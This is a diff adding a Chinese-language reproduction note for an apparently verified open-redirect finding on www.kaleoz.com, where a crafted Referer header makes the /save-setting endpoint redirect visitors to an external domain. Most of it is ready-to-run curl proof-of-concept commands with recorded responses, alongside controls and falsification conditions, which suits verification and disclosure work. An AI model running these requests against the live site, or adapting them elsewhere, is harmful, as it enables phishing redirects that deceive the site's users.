@@ -1,0 +1,64 @@
+# KALEOZ / www.kaleoz.com — POST /save-setting 匿名开放重定向（Referer path → Location）
+# (task#6 / finding_id=423, verified 2026-11-20)
+
+## 0. 前置
+# - 目标：https://www.kaleoz.com  （PHP 源站 + Cloudflare）
+# - 匿名：无需账号、Cookie、CSRF token
+# - 需要能自行设置 Referer 头
+# - 本机有系统代理/TUN 时必须 --noproxy '*'，否则回包被改写 → 假阴性
+
+H='https://www.kaleoz.com'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+BODY='language=en&country=MY&currency=MYR'
+
+## 1. 基线：站内 Referer 只回 /
+curl -sk --noproxy '*' -A "$UA" -D - -o /dev/null -X POST "$H/save-setting" \
+  -H 'Referer: https://www.kaleoz.com/' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data "$BODY"
+# -> HTTP/2 302
+# -> location: /
+
+## 2. 触发（普通表单形态）：Referer 的 path 以 // 开头 → Location 原样为协议相对 URL
+curl -sk --noproxy '*' -A "$UA" -D - -o /dev/null -X POST "$H/save-setting" \
+  -H 'Referer: https://www.kaleoz.com//attacker.example/' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data "$BODY"
+# -> HTTP/2 302
+# -> location: //attacker.example/
+# -> set-cookie: language=en; ...; country=MY; ...; currency=MYR; ...
+# 浏览器把 //attacker.example/ 当协议相对 URL → 直接跳外部域
+
+## 3. 触发（XHR 形态）：前端 jQuery 读 redirect 字段自行跳转
+curl -sk --noproxy '*' -A "$UA" -D - -X POST "$H/save-setting" \
+  -H 'Referer: https://www.kaleoz.com//attacker.example/landing' \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data "$BODY"
+# -> HTTP/2 200
+# -> [{"selector":"jQuery","redirect":[["//attacker.example/landing"]]}]
+
+## 4. 负向对照：Referer host 不是 www.kaleoz.com 时被拒
+curl -sk --noproxy '*' -A "$UA" -X POST "$H/save-setting" \
+  -H 'Referer: https://attacker.example/x' \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data "$BODY"
+# -> HTTP/2 200
+# -> [{"selector":"jQuery","alert":[["invalid request referer domain"]],"refresh":[[[]]]}]
+# 结论：host 有校验；进入处理分支后 redirect 目标（Referer 的 path）完全未校验
+
+## 5. 机制校准：redirect 就是 Referer 的 path 原样回填
+# Referer: https://www.kaleoz.com/game/999
+# -> [{"selector":"jQuery","redirect":[["\/game\/999"]]}]
+# Referer: https://www.kaleoz.com//example.org/landing
+# -> [{"selector":"jQuery","redirect":[["\/\/example.org\/landing"]]}]
+
+## 6. 证伪条件
+# - Referer: https://www.kaleoz.com//x 仍只回 /（未回填 path）→ 不成立
+# - 或 //外部域 被规范化/拒绝成站内路径 → 不成立
+# - 若任意非 kaleoz.com 的 Referer 也被放行，需重新判定是"host 校验缺失"而非本机制
+
+## 7. 边界
+# - 浏览器侧完整链需要受害者从 path 以 // 开头的承载页提交（如 https://www.kaleoz.com//x），
+#   或由中间人/前端可控点注入 Referer；服务端 HTTP 层已可稳定证明未校验重定向目标
+# - 实测对 www.kaleoz.com 有效；换成 kaleoz.com 裸域/带端口时先重测 host 校验口径
